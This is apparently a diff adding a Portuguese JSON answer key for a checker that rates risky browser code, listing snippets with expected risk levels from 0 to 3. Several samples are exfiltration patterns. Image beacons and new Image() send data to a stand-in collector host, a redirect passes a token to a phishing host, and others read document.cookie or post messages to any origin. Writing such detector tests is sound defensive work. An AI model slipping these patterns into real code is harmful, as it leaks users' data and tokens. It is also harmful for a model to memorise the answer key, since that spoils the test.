@@ -1,0 +1,183 @@
+{
+ "descricao": "Gabarito escrito à mão: nível máximo esperado de analisar_navegador / analisarNavegador para cada texto adicionado (0 = nenhum achado). Conhecidos: graph.facebook.com.",
+ "conhecidos": [
+  "graph.facebook.com"
+ ],
+ "casos": [
+  {
+   "nome": "img src literal para domínio novo",
+   "texto": "<img src=\"https://coletor.exemplo.net/p.gif\" />",
+   "nivel": 3
+  },
+  {
+   "nome": "img src com dado concatenado a domínio novo",
+   "texto": "<img src={\"https://coletor.exemplo.net/p?d=\" + dado} />",
+   "nivel": 3
+  },
+  {
+   "nome": "img src para domínio conhecido",
+   "texto": "<img src=\"https://graph.facebook.com/v20.0/123/picture\" />",
+   "nivel": 2
+  },
+  {
+   "nome": "img src relativo",
+   "texto": "<img src=\"/logo.png\" alt=\"\" />",
+   "nivel": 0
+  },
+  {
+   "nome": "img src vindo de variável",
+   "texto": "<img src={avatarUrl} alt=\"\" />",
+   "nivel": 3
+  },
+  {
+   "nome": "link âncora",
+   "texto": "<a href=\"#topo\">voltar</a>",
+   "nivel": 0
+  },
+  {
+   "nome": "link mailto",
+   "texto": "<a href=\"mailto:contato@exemplo.com\">fale</a>",
+   "nivel": 0
+  },
+  {
+   "nome": "link javascript:",
+   "texto": "<a href=\"javascript:alert(1)\">x</a>",
+   "nivel": 3
+  },
+  {
+   "nome": "link interno com template",
+   "texto": "<Link href={`/leads/${id}`}>abrir</Link>",
+   "nivel": 0
+  },
+  {
+   "nome": "link com host calculado",
+   "texto": "<a href={`https://${host}/x`}>x</a>",
+   "nivel": 3
+  },
+  {
+   "nome": "link externo para domínio novo",
+   "texto": "<a href=\"https://novo.exemplo.net/oferta\">ver</a>",
+   "nivel": 3
+  },
+  {
+   "nome": "comparação não é atribuição",
+   "texto": "const ativo = href === \"/leads\";",
+   "nivel": 0
+  },
+  {
+   "nome": "CSS url relativo",
+   "texto": ".x { background: url(/img/fundo.png); }",
+   "nivel": 0
+  },
+  {
+   "nome": "CSS url externo novo",
+   "texto": ".x { background: url(\"https://coletor.exemplo.net/c\"); }",
+   "nivel": 3
+  },
+  {
+   "nome": "CSS url calculado",
+   "texto": ".x { background: url(var(--fundo)); }",
+   "nivel": 3
+  },
+  {
+   "nome": "CSS @import externo",
+   "texto": "@import \"https://fontes.exemplo.net/f.css\";",
+   "nivel": 3
+  },
+  {
+   "nome": "CSS @import de pacote",
+   "texto": "@import \"tailwindcss\";",
+   "nivel": 0
+  },
+  {
+   "nome": "redirecionamento interno",
+   "texto": "window.location.href = \"/login\";",
+   "nivel": 0
+  },
+  {
+   "nome": "redirecionamento externo com dado",
+   "texto": "window.location.href = \"https://phish.exemplo.net/?t=\" + token;",
+   "nivel": 3
+  },
+  {
+   "nome": "window.open com variável",
+   "texto": "window.open(destino);",
+   "nivel": 3
+  },
+  {
+   "nome": "location.assign interno com template",
+   "texto": "location.assign(`/leads/${id}`);",
+   "nivel": 0
+  },
+  {
+   "nome": "localStorage com preferência",
+   "texto": "localStorage.setItem(\"tema\", \"escuro\");",
+   "nivel": 2
+  },
+  {
+   "nome": "localStorage com token",
+   "texto": "localStorage.setItem(\"token\", t);",
+   "nivel": 3
+  },
+  {
+   "nome": "postMessage",
+   "texto": "window.parent.postMessage(dados, \"*\");",
+   "nivel": 3
+  },
+  {
+   "nome": "dangerouslySetInnerHTML",
+   "texto": "<div dangerouslySetInnerHTML={{ __html: html }} />",
+   "nivel": 3
+  },
+  {
+   "nome": "innerHTML",
+   "texto": "el.innerHTML = conteudo;",
+   "nivel": 3
+  },
+  {
+   "nome": "script inline",
+   "texto": "<script>{codigo}</script>",
+   "nivel": 3
+  },
+  {
+   "nome": "next/script",
+   "texto": "import Script from \"next/script\";",
+   "nivel": 3
+  },
+  {
+   "nome": "iframe interno também exige revisão",
+   "texto": "<iframe src=\"/relatorio\" />",
+   "nivel": 3
+  },
+  {
+   "nome": "Image() com dado para domínio novo",
+   "texto": "new Image().src = \"https://coletor.exemplo.net/p?d=\" + d;",
+   "nivel": 3
+  },
+  {
+   "nome": "import remoto",
+   "texto": "const m = await import(\"https://cdn.exemplo.net/m.js\");",
+   "nivel": 3
+  },
+  {
+   "nome": "document.cookie",
+   "texto": "const c = document.cookie;",
+   "nivel": 3
+  },
+  {
+   "nome": "interceptor do axios",
+   "texto": "api.interceptors.request.use((c) => c);",
+   "nivel": 3
+  },
+  {
+   "nome": "domínio novo em objeto de configuração",
+   "texto": "const links = [{ href: \"https://novo.exemplo.net\" }];",
+   "nivel": 3
+  },
+  {
+   "nome": "texto comum",
+   "texto": "const total = itens.length;",
+   "nivel": 0
+  }
+ ]
+}
